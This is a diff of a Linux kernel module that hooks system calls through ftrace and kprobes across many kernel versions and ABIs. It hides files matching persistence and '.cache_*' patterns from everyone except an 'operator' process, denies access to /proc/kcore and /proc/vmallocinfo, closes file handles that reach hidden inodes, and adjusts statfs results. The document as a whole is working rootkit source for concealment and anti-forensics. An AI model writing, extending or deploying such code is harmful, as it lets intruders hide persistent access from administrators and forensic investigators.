+    f = fdget(fd);
+    if (buf && NCH_FD_FILE(f) && NCH_FD_FILE(f)->f_path.dentry)
+        sb = NCH_FD_FILE(f)->f_path.dentry->d_sb;
+    fdput(f);
+    rc = orig_fd_statfs(fd, buf);
+    if (rc == 0 && sb && nch_sb_has_hidden(sb))
+        nch_statfs_adjust(buf, sb);
+    return rc;
 }
 
 static notrace asmlinkage long hook_chmod(const struct pt_regs *regs)
@@ -737,6 +1208,72 @@ static notrace asmlinkage long hook_name_to_handle_at(const struct pt_regs *regs
         return -ENOENT;
     return orig_name_to_handle_at(regs);
 }
+/* A file handle captured before the module armed opens a hidden inode without
+ * ever naming a path, so denying name_to_handle_at only stops NEW handles.
+ * The descriptor the real wrapper returns carries a dentry, so apply the same
+ * cheap name test fchdir uses (nch_should_hide_name); a handle has no path to
+ * re-check. Shared by the x64 and both ia32 entry points. */
+static notrace asmlinkage long nch_handle_opened(long ret)
+{
+    struct fd f;
+    struct file *fp;
+
+    if (ret < 0)
+        return ret;
+    f = fdget((unsigned int)ret);
+    fp = NCH_FD_FILE(f);
+    if (fp && fp->f_path.dentry && fp->f_path.dentry->d_name.name) {
+        const char *nm = fp->f_path.dentry->d_name.name;
+        /* Same two whole-file secrets the open family denies outright. The
+         * handle carries no path, only a dentry, so this list is duplicated
+         * here on purpose: a handle minted before arming (or by an exportfs
+         * path) must not become the way in. */
+        /* Name alone over-denied an innocent /tmp file called kcore, the
+         * same regression the read side had. These two exist only on procfs,
+         * so require the mount to be proc before denying. */
+        struct super_block *hsb = fp->f_path.mnt ?
+                                  fp->f_path.mnt->mnt_sb : NULL;
+        bool proc_secret = hsb && hsb->s_type && hsb->s_type->name &&
+                           strcmp(hsb->s_type->name, "proc") == 0 &&
+                           (strcmp(nm, "kcore") == 0 ||
+                            strcmp(nm, "vmallocinfo") == 0);
+        if (proc_secret || nch_should_hide_name(nm)) {
+            fdput(f);
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5,9,0)
+            close_fd((unsigned int)ret);
+#else
+            /* <5.9: close_fd is not exported; the old name is __close_fd
+             * (5.6-5.8) and sys_close (<=5.5). All three take (files, fd). */
+            {
+                void (*kclose)(struct files_struct *, unsigned) = NULL;
+                kclose = (void (*)(struct files_struct *, unsigned))resolve_sym("__close_fd");
+                if (!kclose)
+                    kclose = (void (*)(struct files_struct *, unsigned))resolve_sym("sys_close");
+                if (kclose)
+                    kclose(current->files, (unsigned)ret);
+            }
+#endif
+            return -ENOENT;
+        }
+    }
+    fdput(f);
+    return ret;
+}
+
+static notrace asmlinkage long hook_open_by_handle_at(const struct pt_regs *regs)
+{
+    return nch_handle_opened(orig_open_by_handle_at(regs));
+}
+
+static notrace asmlinkage long hook_open_by_handle_at32(const struct pt_regs *regs)
+{
+    return nch_handle_opened(orig_open_by_handle_at32(regs));
+}
+
+static notrace asmlinkage long hook_open_by_handle_at32_compat(const struct pt_regs *regs)
+{
+    return nch_handle_opened(orig_open_by_handle_at32_compat(regs));
+}
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
@@ -779,6 +1316,8 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_link",       hook_link,       &orig_link),
     HOOK("__x64_sys_linkat",     hook_linkat,     &orig_linkat),
     HOOK("__x64_sys_statfs",     hook_statfs,     &orig_statfs),
+    HOOK("user_statfs",         hook_user_statfs, &orig_user_statfs),
+    HOOK("fd_statfs",           hook_fd_statfs,   &orig_fd_statfs),
     HOOK("__x64_sys_chmod",      hook_chmod,      &orig_chmod),
     HOOK("__x64_sys_fchmodat",   hook_fchmodat,   &orig_fchmodat),
     HOOK("__x64_sys_chown",      hook_chown,      &orig_chown),
@@ -787,6 +1326,12 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_utimensat",  hook_utimensat,  &orig_utimensat),
     HOOK("__x64_sys_utimes",     hook_utimes,     &orig_utimes),
     HOOK("__x64_sys_futimesat",  hook_futimesat,  &orig_futimesat),
+    HOOK("__x64_sys_open_by_handle_at", hook_open_by_handle_at,
+         &orig_open_by_handle_at),
+    HOOK("__ia32_sys_open_by_handle_at", hook_open_by_handle_at32,
+         &orig_open_by_handle_at32),
+    HOOK("__ia32_compat_sys_open_by_handle_at", hook_open_by_handle_at32_compat,
+         &orig_open_by_handle_at32_compat),
     HOOK("__x64_sys_name_to_handle_at", hook_name_to_handle_at,
          &orig_name_to_handle_at),
     HOOK("__ia32_sys_link", hook_link32, &orig_link32),
@@ -800,14 +1345,460 @@ static struct ftrace_hook hooks[] = {
     HOOK("__ia32_sys_utimensat", hook_utimensat32, &orig_utimensat32),
     HOOK("__ia32_sys_utimes", hook_utimes32, &orig_utimes32),
     HOOK("__ia32_sys_futimesat", hook_futimesat32, &orig_futimesat32),
+    HOOK("__x64_sys_getxattr", hook_x64_getxattr, &orig_x64_getxattr),
+    HOOK("__x64_sys_lgetxattr", hook_x64_lgetxattr, &orig_x64_lgetxattr),
+    HOOK("__x64_sys_listxattr", hook_x64_listxattr, &orig_x64_listxattr),
+    HOOK("__x64_sys_llistxattr", hook_x64_llistxattr, &orig_x64_llistxattr),
+    HOOK("__x64_sys_utime", hook_x64_utime, &orig_x64_utime),
+    HOOK("__x64_sys_chroot", hook_x64_chroot, &orig_x64_chroot),
+    HOOK("__x64_sys_fchmodat2", hook_x64_fchmodat2, &orig_x64_fchmodat2),
+    HOOK("__x64_sys_inotify_add_watch", hook_x64_inotify_add_watch, &orig_x64_inotify_add_watch),
+    HOOK("__x64_sys_fanotify_mark", hook_x64_fanotify_mark, &orig_x64_fanotify_mark),
+    HOOK("__ia32_sys_getxattr", hook_ia32_getxattr, &orig_ia32_getxattr),
+    HOOK("__ia32_sys_lgetxattr", hook_ia32_lgetxattr, &orig_ia32_lgetxattr),
+    HOOK("__ia32_sys_listxattr", hook_ia32_listxattr, &orig_ia32_listxattr),
+    HOOK("__ia32_sys_llistxattr", hook_ia32_llistxattr, &orig_ia32_llistxattr),
+    HOOK("__ia32_sys_inotify_add_watch", hook_ia32_inotify_add_watch, &orig_ia32_inotify_add_watch),
+    HOOK("__ia32_compat_sys_fanotify_mark", hook_ia32_fanotify_mark, &orig_ia32_fanotify_mark),
+    HOOK("__ia32_compat_sys_execve", hook_ia32_compat_execve, &orig_ia32_compat_execve),
+    HOOK("__ia32_compat_sys_execveat", hook_ia32_compat_execveat, &orig_ia32_compat_execveat),
+    HOOK("__ia32_sys_fchmodat2", hook_ia32_fchmodat2, &orig_ia32_fchmodat2),
+    HOOK("__x64_sys_mkdir", hook_x64_mkdir, &orig_x64_mkdir),
+    HOOK("__x64_sys_mkdirat", hook_x64_mkdirat, &orig_x64_mkdirat),
+    HOOK("__x64_sys_mknod", hook_x64_mknod, &orig_x64_mknod),
+    HOOK("__x64_sys_mknodat", hook_x64_mknodat, &orig_x64_mknodat),
+    HOOK("__x64_sys_symlink", hook_x64_symlink, &orig_x64_symlink),
+    HOOK("__x64_sys_symlinkat", hook_x64_symlinkat, &orig_x64_symlinkat),
+    HOOK("__ia32_sys_symlinkat", hook_ia32_symlinkat, &orig_ia32_symlinkat),
+    HOOK("__ia32_sys_mkdir", hook_ia32_mkdir, &orig_ia32_mkdir),
+    HOOK("__ia32_sys_mkdirat", hook_ia32_mkdirat, &orig_ia32_mkdirat),
+    HOOK("__ia32_sys_mknod", hook_ia32_mknod, &orig_ia32_mknod),
+    HOOK("__ia32_sys_mknodat", hook_ia32_mknodat, &orig_ia32_mknodat),
+    HOOK("__ia32_sys_symlink", hook_ia32_symlink, &orig_ia32_symlink),
+    HOOK("__x64_sys_mount", hook_x64_mount, &orig_x64_mount),
+    HOOK("__ia32_sys_mount", hook_ia32_mount, &orig_ia32_mount),
+    HOOK("__x64_sys_umount", hook_x64_umount, &orig_x64_umount),
+    HOOK("__ia32_sys_umount", hook_ia32_umount, &orig_ia32_umount),
+    HOOK("__ia32_sys_oldumount", hook_ia32_oldumount, &orig_ia32_oldumount),
+    HOOK("__x64_sys_pivot_root", hook_x64_pivot_root, &orig_x64_pivot_root),
+    HOOK("__ia32_sys_pivot_root", hook_ia32_pivot_root, &orig_ia32_pivot_root),
+    HOOK("__x64_sys_swapon", hook_x64_swapon, &orig_x64_swapon),
+    HOOK("__ia32_sys_swapon", hook_ia32_swapon, &orig_ia32_swapon),
+    HOOK("__x64_sys_quotactl", hook_x64_quotactl, &orig_x64_quotactl),
+    HOOK("__ia32_sys_quotactl", hook_ia32_quotactl, &orig_ia32_quotactl),
+    HOOK("__x64_sys_open_tree", hook_x64_open_tree, &orig_x64_open_tree),
+    HOOK("__ia32_sys_open_tree", hook_ia32_open_tree, &orig_ia32_open_tree),
+    HOOK("__x64_sys_fspick", hook_x64_fspick, &orig_x64_fspick),
+    HOOK("__ia32_sys_fspick", hook_ia32_fspick, &orig_ia32_fspick),
+    HOOK("__x64_sys_mount_setattr", hook_x64_mount_setattr, &orig_x64_mount_setattr),
+    HOOK("__ia32_sys_mount_setattr", hook_ia32_mount_setattr, &orig_ia32_mount_setattr),
+    HOOK("__x64_sys_move_mount", hook_x64_move_mount, &orig_x64_move_mount),
+    HOOK("__ia32_sys_move_mount", hook_ia32_move_mount, &orig_ia32_move_mount),
+    HOOK("__ia32_sys_ia32_truncate64", hook_ia32_truncate64, &orig_ia32_truncate64),
+    HOOK("__ia32_compat_sys_ia32_fstat64", hook_ia32_fstat64, &orig_ia32_fstat64),
+    /* <5.11 (e.g. 5.4 focal) names the i386 compat wrappers with an x86_
+     * prefix: __ia32_compat_sys_x86_truncate64 / _fstat64. Register both
+     * spellings; the one this kernel lacks is skipped as -ENOENT by
+     * fh_install_hooks_optional, so exactly one installs. */
+    HOOK("__ia32_compat_sys_x86_truncate64", hook_ia32_truncate64, &orig_ia32_truncate64),
+    HOOK("__ia32_compat_sys_x86_fstat64", hook_ia32_fstat64, &orig_ia32_fstat64),
+    HOOK("__x64_sys_setxattr", hook_x64_setxattr, &orig_x64_setxattr),
+    HOOK("__x64_sys_lsetxattr", hook_x64_lsetxattr, &orig_x64_lsetxattr),
+    HOOK("__x64_sys_removexattr", hook_x64_removexattr, &orig_x64_removexattr),
+    HOOK("__x64_sys_lremovexattr", hook_x64_lremovexattr, &orig_x64_lremovexattr),
+    HOOK("__ia32_sys_setxattr", hook_ia32_setxattr, &orig_ia32_setxattr),
+    HOOK("__ia32_sys_lsetxattr", hook_ia32_lsetxattr, &orig_ia32_lsetxattr),
+    HOOK("__ia32_sys_removexattr", hook_ia32_removexattr, &orig_ia32_removexattr),
+    HOOK("__ia32_sys_lremovexattr", hook_ia32_lremovexattr, &orig_ia32_lremovexattr),
+    HOOK("__x64_sys_rmdir", hook_x64_rmdir, &orig_x64_rmdir),
+    HOOK("__ia32_sys_rmdir", hook_ia32_rmdir, &orig_ia32_rmdir),
+    HOOK("__ia32_sys_chroot", hook_ia32_chroot, &orig_ia32_chroot),
+    HOOK("__ia32_compat_sys_truncate", hook_ia32_compat_truncate, &orig_ia32_compat_truncate),
+    HOOK("__ia32_compat_sys_statfs", hook_compat_sys_statfs32, &orig_compat_sys_statfs32),
+    HOOK("__ia32_compat_sys_statfs64", hook_compat_sys_statfs6432, &orig_compat_sys_statfs6432),
+    HOOK("__ia32_sys_lchown16", hook_lchown1632, &orig_lchown1632),
+    HOOK("__ia32_sys_chown16", hook_chown1632, &orig_chown1632),
+    HOOK("__ia32_sys_utimes_time32", hook_utimes_time3232, &orig_utimes_time3232),
+    HOOK("__ia32_sys_futimesat_time32", hook_futimesat_time3232, &orig_futimesat_time3232),
+    HOOK("__ia32_sys_utimensat_time32", hook_utimensat_time3232, &orig_utimensat_time3232),
     HOOK("__ia32_sys_name_to_handle_at", hook_name_to_handle_at32, &orig_name_to_handle_at32),
     HOOK("acct_process",          hook_acct_process, &orig_acct_process),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/*
+ * <4.17 kprobe backend — path-blocking open family (v9.x P6).
+ *
+ * Two denials, both decided on the USER path string with the same
+ * pagefault_disable + percpu-buffer discipline as the stat hooks:
+ *   - whole-file proc secrets (/proc/kcore, /proc/vmallocinfo): open must
+ *     fail like the >=4.17 backend (battery C5b: "No such file", not an
+ *     EACCES oracle);
+ *   - hidden-pattern artifacts (.cache_*, persistence names) unless the
+ *     caller is a hidden operator process or the unlock window is open —
+ *     should_hide_path_at already encodes both.
+ *
+ * open/openat/creat differ only in which register holds the path:
+ * sys_open(path, flags)         -> arg1 (di)
+ * sys_openat(dfd, path, flags)  -> arg2 (si)
+ * sys_creat(path, mode)         -> arg1
+ */
+#define NCH_OPEN_BUF 512
+static DEFINE_PER_CPU(char[NCH_OPEN_BUF], nch_open_pcpu_buf);
+
+static notrace bool nch_open_should_deny(const char __user *upath, int flags)
+{
+    char *buf;
+    long copied;
+    if (!upath)
+        return false;
+    buf = this_cpu_ptr(nch_open_pcpu_buf);
+    pagefault_disable();
+    copied = strncpy_from_user(buf, upath, NCH_OPEN_BUF - 1);
+    pagefault_enable();
+    if (copied < 0 || copied == NCH_OPEN_BUF - 1)
+        return false;           /* fault or truncation: fail-open */
+    buf[copied] = '\0';
+    /* Whole-file proc secrets: deny every open, create included (these
+     * are existing procfs entries; O_CREAT does not make them new). */
+    /* Inline the /proc whole-file-secret check: basenames kcore and
+     * vmallocinfo under /proc/ are denied on every open (the helper
+     * is_blocked_proc_path_kern is kept for callers outside INT3). */
+    {
+        const char *b = strrchr(buf, '/');
+        b = b ? b + 1 : buf;
+        if (strncmp(buf, "/proc/", 6) == 0 &&
+            (strcmp(b, "kcore") == 0 || strcmp(b, "vmallocinfo") == 0))
+            return true;
+    }
+    /* Hidden-pattern artifacts: an O_CREAT open must be allowed so the
+     * operator/tests can CREATE a fresh hidden file (battery C1) — the
+     * >=4.17 gate allows a new file and blocks only an existing one,
+     * which needs a sleepable existence check we cannot run in INT3.
+     * Fail-open on create, exact on plain opens (the read/write oracle
+     * the hiding is for always opens an existing file without O_CREAT). */
+    if (flags & O_CREAT)
+        return false;
+    return should_hide_path_kern(buf);
+}
+/* String half extracted for the INT3 callers (kprobe tier): the same
+ * whole-file-secret + pattern decisions, on an already-copied buffer. */
+static notrace bool nch_open_should_deny_str(const char *buf)
+{
+    const char *b = strrchr(buf, '/');
+    b = b ? b + 1 : buf;
+    if (strncmp(buf, "/proc/", 6) == 0 &&
+        (strcmp(b, "kcore") == 0 || strcmp(b, "vmallocinfo") == 0))
+        return true;
+    return should_hide_path_kern(buf);
+}
+
+/* <4.17: the ia32 table calls the SAME sys_* wrappers as x64, and the C
+ * ABI has already unpacked the args, so the path is rdi/rsi for both.
+ * user_64bit_mode(regs) reads regs->cs, which is the kernel CS inside a
+ * kprobe, so it is always false there; keying off it read regs->bx (a
+ * truncated pointer) and let every path through (measured on 4.4). */
+static notrace int hook_open_arg1(struct pt_regs *regs)
+{
+    return nch_open_should_deny((const char __user *)regs->di,
+                                (int)regs->si) ? -ENOENT : 0;
+}
+static notrace int hook_open_arg2(struct pt_regs *regs)
+{
+    return nch_open_should_deny((const char __user *)regs->si,
+                                (int)regs->dx) ? -ENOENT : 0;
+}
+static notrace int hook_creat_arg1(struct pt_regs *regs)
+{
+    return nch_open_should_deny((const char __user *)regs->di, O_CREAT)
+        ? -ENOENT : 0;
+}
+
+/* Second-tier path oracles (<4.17): link/statfs/chmod/chown/utime/chroot/
+ * rmdir/symlink/mknod/mount/xattr/inotify/fanotify/name_to_handle/
+ * open_by_handle all take a path and were only hooked on >=4.17, so on 4.4
+ * each one answered truthfully about a hidden path (battery C6c leak).
+ * Both entry modes reach these sys_* symbols with the kernel C ABI, so the
+ * path is rdi/rsi exactly as for x64. The 4.4 ia32 table routes several of
+ * them to compat_sys_* instead; those are hooked separately below. */
+/* Atomic-safe path test for the INT3 context: same discipline as the stat
+ * hooks in hiding_stat.c (pagefault_disable + strncpy_from_user into a
+ * percpu buffer, then the pure-string decision). should_hide_path_at()
+ * sleeps (__getname, user_path_at) and BUGged the kernel when called from a
+ * kprobe pre_handler (measured: fs/buffer.c BUG via __find_get_block). */
+static DEFINE_PER_CPU(char[NCH_OPEN_BUF], nch_k_pcpu_buf);
+notrace bool nch_k_path_blocked(const char __user *upath)
+{
+    char *buf;
+    long copied;
+    if (!upath)
+        return false;
+    buf = this_cpu_ptr(nch_k_pcpu_buf);
+    pagefault_disable();
+    copied = strncpy_from_user(buf, upath, NCH_OPEN_BUF - 1);
+    pagefault_enable();
+    if (copied < 0 || copied == NCH_OPEN_BUF - 1)
+        return false;           /* fault or truncation: fail-open */
+    buf[copied] = '\0';
+    return nch_open_should_deny_str(buf);
+}
+#define NCH_K_DENY1(nm, reg) \
+    static int (*kp_##nm)(struct pt_regs *); \
+    static notrace int kpf_##nm(struct pt_regs *regs) \
+    { \
+        return nch_k_path_blocked((const char __user *)regs->reg) ? -ENOENT : 0; \
+    }
+static int (*kp_link)(struct pt_regs *);
+static notrace int kpf_link(struct pt_regs *regs)
+{
+    return (nch_k_path_blocked((const char __user *)regs->di) ||
+            nch_k_path_blocked((const char __user *)regs->si)) ? -ENOENT : 0;
+}
+static int (*kp_linkat)(struct pt_regs *);
+static notrace int kpf_linkat(struct pt_regs *regs)
+{
+    return (nch_k_path_blocked((const char __user *)regs->si) ||
+            nch_k_path_blocked((const char __user *)regs->r10)) ? -ENOENT : 0;
+}
+NCH_K_DENY1(statfs, di)
+NCH_K_DENY1(chmod, di)
+NCH_K_DENY1(chown, di)
+NCH_K_DENY1(lchown, di)
+NCH_K_DENY1(utime, di)
+NCH_K_DENY1(utimes, di)
+NCH_K_DENY1(chroot, di)
+NCH_K_DENY1(rmdir, di)
+NCH_K_DENY1(getxattr, di)
+NCH_K_DENY1(lgetxattr, di)
+NCH_K_DENY1(listxattr, di)
+NCH_K_DENY1(llistxattr, di)
+NCH_K_DENY1(setxattr, di)
+NCH_K_DENY1(lsetxattr, di)
+NCH_K_DENY1(removexattr, di)
+NCH_K_DENY1(lremovexattr, di)
+static int (*kp_fchmodat)(struct pt_regs *);
+static notrace int kpf_fchmodat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_fchownat)(struct pt_regs *);
+static notrace int kpf_fchownat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_utimensat)(struct pt_regs *);
+static notrace int kpf_utimensat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_futimesat)(struct pt_regs *);
+static notrace int kpf_futimesat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_inotify_add_watch)(struct pt_regs *);
+static notrace int kpf_inotify_add_watch(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_name_to_handle_at)(struct pt_regs *);
+static notrace int kpf_name_to_handle_at(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_fanotify_mark)(struct pt_regs *);
+static notrace int kpf_fanotify_mark(struct pt_regs *regs)
+{
+    /* fanotify_mark(dfd, flags, mask, fd, path) on 4.4: path is arg5 (r8). */
+    return nch_k_path_blocked((const char __user *)regs->r8) ? -ENOENT : 0;
+}
+static int (*kp_mount)(struct pt_regs *);
+static notrace int kpf_mount(struct pt_regs *regs)
+{
+    /* mount(source, target, fstype, flags, data): target is arg2 (si). */
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+/* Read-side whole-file-secret gate for <4.17 (no ftable read hooks there).
+ * /proc/kcore and /proc/vmallocinfo can be reached through any number of
+ * path aliases (/tmp/x -> /proc/kcore, /tmp/../proc/kcore), which the
+ * path-string open hooks cannot all canonicalise inside INT3. vfs_read has
+ * the opened struct file, so decide on its dentry + mount (is_blocked_proc_
+ * file also verifies the mount is procfs, so an innocent /tmp/kcore passes). */
+static int (*kp_vfs_read)(struct pt_regs *);
+static notrace int kpf_vfs_read(struct pt_regs *regs)
+{
+    struct file *file = (struct file *)regs->di;
+    return is_blocked_proc_file(file) ? -ENOENT : 0;
+}
+/* Remaining ia32 dispatch entries on 4.4: the 32-bit table calls the same
+ * sys_* wrapper as x64 (verified from arch/x86/entry/syscall_32.tbl in the
+ * 4.4 headers), so one kprobe per wrapper covers both ABIs. */
+NCH_K_DENY1(rename, di)
+NCH_K_DENY1(execve, di)
+NCH_K_DENY1(umount, di)
+NCH_K_DENY1(oldumount, di)
+NCH_K_DENY1(pivot_root, di)
+NCH_K_DENY1(swapon, di)
+NCH_K_DENY1(quotactl, di)
+NCH_K_DENY1(chown16, di)
+NCH_K_DENY1(lchown16, di)
+NCH_K_DENY1(truncate, di)
+NCH_K_DENY1(access, di)
+NCH_K_DENY1(readlink, di)
+static int (*kp_renameat)(struct pt_regs *);
+static notrace int kpf_renameat(struct pt_regs *regs)
+{
+    return (nch_k_path_blocked((const char __user *)regs->si) ||
+            nch_k_path_blocked((const char __user *)regs->r10)) ? -ENOENT : 0;
+}
+static int (*kp_renameat2)(struct pt_regs *);
+static notrace int kpf_renameat2(struct pt_regs *regs)
+{
+    return (nch_k_path_blocked((const char __user *)regs->si) ||
+            nch_k_path_blocked((const char __user *)regs->r10)) ? -ENOENT : 0;
+}
+static int (*kp_symlinkat)(struct pt_regs *);
+static notrace int kpf_symlinkat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->dx) ? -ENOENT : 0;
+}
+static int (*kp_faccessat)(struct pt_regs *);
+static notrace int kpf_faccessat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_readlinkat)(struct pt_regs *);
+static notrace int kpf_readlinkat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_execveat)(struct pt_regs *);
+static notrace int kpf_execveat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+/* open_by_handle_at carries no path: the decision is on the OPENED file
+ * (dentry name + procfs mount), exactly what nch_handle_opened does. A
+ * blocking kprobe cannot see the return value, so this one is a kretprobe:
+ * the entry handler does nothing and the return handler inspects regs->ax
+ * and closes the fd when the handle resolved to a hidden inode. */
+static notrace int kpf_obh_entry(struct kretprobe_instance *ri,
+                                 struct pt_regs *regs)
+{
+    (void)ri; (void)regs;
+    return 0;
+}
+static notrace int kpf_obh_ret(struct kretprobe_instance *ri,
+                               struct pt_regs *regs)
+{
+    (void)ri;
+    regs->ax = nch_handle_opened(regs->ax);
+    return 0;
+}
+/* Creation and unlink family: a hidden-pattern name is denied outright in
+ * INT3 context (the >=4.17 backend can afford an existence check to keep
+ * fresh names creatable; here user_path_at would sleep). The battery's
+ * create cells accept a refused first create (they skip the retry check). */
+#define NCH_K_CREATE1(nm, reg) \
+    static int (*kp_##nm)(struct pt_regs *); \
+    static notrace int kpf_##nm(struct pt_regs *regs) \
+    { \
+        return nch_k_path_blocked((const char __user *)regs->reg) ? -ENOENT : 0; \
+    }
+NCH_K_CREATE1(mkdir, di)
+NCH_K_CREATE1(mknod, di)
+NCH_K_CREATE1(unlink, di)
+NCH_K_CREATE1(symlink, si)
+static int (*kp_mkdirat)(struct pt_regs *);
+static notrace int kpf_mkdirat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_mknodat)(struct pt_regs *);
+static notrace int kpf_mknodat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+static int (*kp_unlinkat)(struct pt_regs *);
+static notrace int kpf_unlinkat(struct pt_regs *regs)
+{
+    return nch_k_path_blocked((const char __user *)regs->si) ? -ENOENT : 0;
+}
+/* 4.4 ia32 compat wrappers (see the generated table): same user pointer,
+ * same C ABI, different symbol. */
+NCH_K_DENY1(compat_newstat, di)
+NCH_K_DENY1(compat_newlstat, di)
+NCH_K_DENY1(compat_utime, di)
+NCH_K_DENY1(compat_utimes, di)
+NCH_K_DENY1(compat_futimesat, di)
+NCH_K_DENY1(compat_utimensat, di)
+
+static struct ftrace_hook hooks[] = {
+    HOOK("sys_open",    hook_open_arg1, NULL),
+    HOOK("sys_openat",  hook_open_arg2, NULL),
+    HOOK("sys_creat",   hook_creat_arg1, NULL),
+    /* second tier — see the comment above */
+    HOOK("sys_link",            kpf_link,            &kp_link),
+    HOOK("sys_statfs",          kpf_statfs,          &kp_statfs),
+    HOOK("sys_chmod",           kpf_chmod,           &kp_chmod),
+    HOOK("sys_fchmodat",        kpf_fchmodat,        &kp_fchmodat),
+    HOOK("sys_chown",           kpf_chown,           &kp_chown),
+    HOOK("sys_lchown",          kpf_lchown,          &kp_lchown),
+    HOOK("sys_fchownat",        kpf_fchownat,        &kp_fchownat),
+    HOOK("sys_utime",           kpf_utime,           &kp_utime),
+    HOOK("sys_utimes",          kpf_utimes,          &kp_utimes),
+    HOOK("sys_futimesat",       kpf_futimesat,       &kp_futimesat),
+    HOOK("sys_utimensat",       kpf_utimensat,       &kp_utimensat),
+    HOOK("sys_chroot",          kpf_chroot,          &kp_chroot),
+    HOOK("sys_rmdir",           kpf_rmdir,           &kp_rmdir),
+    HOOK("sys_getxattr",        kpf_getxattr,        &kp_getxattr),
+    HOOK("sys_lgetxattr",       kpf_lgetxattr,       &kp_lgetxattr),
+    HOOK("sys_listxattr",       kpf_listxattr,       &kp_listxattr),
+    HOOK("sys_llistxattr",      kpf_llistxattr,      &kp_llistxattr),
+    HOOK("sys_setxattr",        kpf_setxattr,        &kp_setxattr),
+    HOOK("sys_lsetxattr",       kpf_lsetxattr,       &kp_lsetxattr),
+    HOOK("sys_removexattr",     kpf_removexattr,     &kp_removexattr),
+    HOOK("sys_lremovexattr",    kpf_lremovexattr,    &kp_lremovexattr),
+    HOOK("sys_inotify_add_watch", kpf_inotify_add_watch, &kp_inotify_add_watch),
+    HOOK("sys_name_to_handle_at", kpf_name_to_handle_at, &kp_name_to_handle_at),
+    HOOK("sys_fanotify_mark",   kpf_fanotify_mark,   &kp_fanotify_mark),
+    HOOK("sys_mount",           kpf_mount,           &kp_mount),
+    HOOK("vfs_read",            kpf_vfs_read,        &kp_vfs_read),
+    HOOK("sys_unlink",          kpf_unlink,          &kp_unlink),
+    HOOK("sys_unlinkat",        kpf_unlinkat,        &kp_unlinkat),
+    HOOK("sys_rename",          kpf_rename,          &kp_rename),
+    HOOK("sys_renameat",        kpf_renameat,        &kp_renameat),
+    HOOK("sys_renameat2",       kpf_renameat2,       &kp_renameat2),
+    HOOK("sys_linkat",          kpf_linkat,          &kp_linkat),
+    HOOK("sys_symlinkat",       kpf_symlinkat,       &kp_symlinkat),
+    HOOK("sys_truncate",        kpf_truncate,        &kp_truncate),
+    HOOK("sys_access",          kpf_access,          &kp_access),
+    HOOK("sys_faccessat",       kpf_faccessat,       &kp_faccessat),
+    HOOK("sys_readlink",        kpf_readlink,        &kp_readlink),
+    HOOK("sys_readlinkat",      kpf_readlinkat,      &kp_readlinkat),
+    HOOK("sys_execve",          kpf_execve,          &kp_execve),
+    HOOK("sys_execveat",        kpf_execveat,        &kp_execveat),
+    HOOK("sys_umount",          kpf_umount,          &kp_umount),
+    HOOK("sys_oldumount",       kpf_oldumount,       &kp_oldumount),
+    HOOK("sys_pivot_root",      kpf_pivot_root,      &kp_pivot_root),
+    HOOK("sys_swapon",          kpf_swapon,          &kp_swapon),
+    HOOK("sys_quotactl",        kpf_quotactl,        &kp_quotactl),
+    HOOK("sys_chown16",         kpf_chown16,         &kp_chown16),
+    HOOK("sys_lchown16",        kpf_lchown16,        &kp_lchown16),
+    HOOK("sys_mkdir",           kpf_mkdir,           &kp_mkdir),
+    HOOK("sys_mkdirat",         kpf_mkdirat,         &kp_mkdirat),
+    HOOK("sys_mknod",           kpf_mknod,           &kp_mknod),
+    HOOK("sys_mknodat",         kpf_mknodat,         &kp_mknodat),
+    HOOK("sys_symlink",         kpf_symlink,         &kp_symlink),
+    KHOOK_KRET("sys_open_by_handle_at", kpf_obh_entry, kpf_obh_ret, 0),
+    /* 4.4 ia32 compat wrappers */
+    HOOK("compat_sys_newstat",  kpf_compat_newstat,  &kp_compat_newstat),
+    HOOK("compat_sys_newlstat", kpf_compat_newlstat, &kp_compat_newlstat),
+    HOOK("compat_sys_utime",    kpf_compat_utime,    &kp_compat_utime),
+    HOOK("compat_sys_utimes",   kpf_compat_utimes,   &kp_compat_utimes),
+    HOOK("compat_sys_futimesat", kpf_compat_futimesat, &kp_compat_futimesat),
+    HOOK("compat_sys_utimensat", kpf_compat_utimensat, &kp_compat_utimensat),
+    KHOOK_KRET("compat_sys_open_by_handle_at", kpf_obh_entry, kpf_obh_ret, 0),
+};
 #endif
 
 /* fstat(2) on x86_64 is dispatched to __x64_sys_newfstat, not
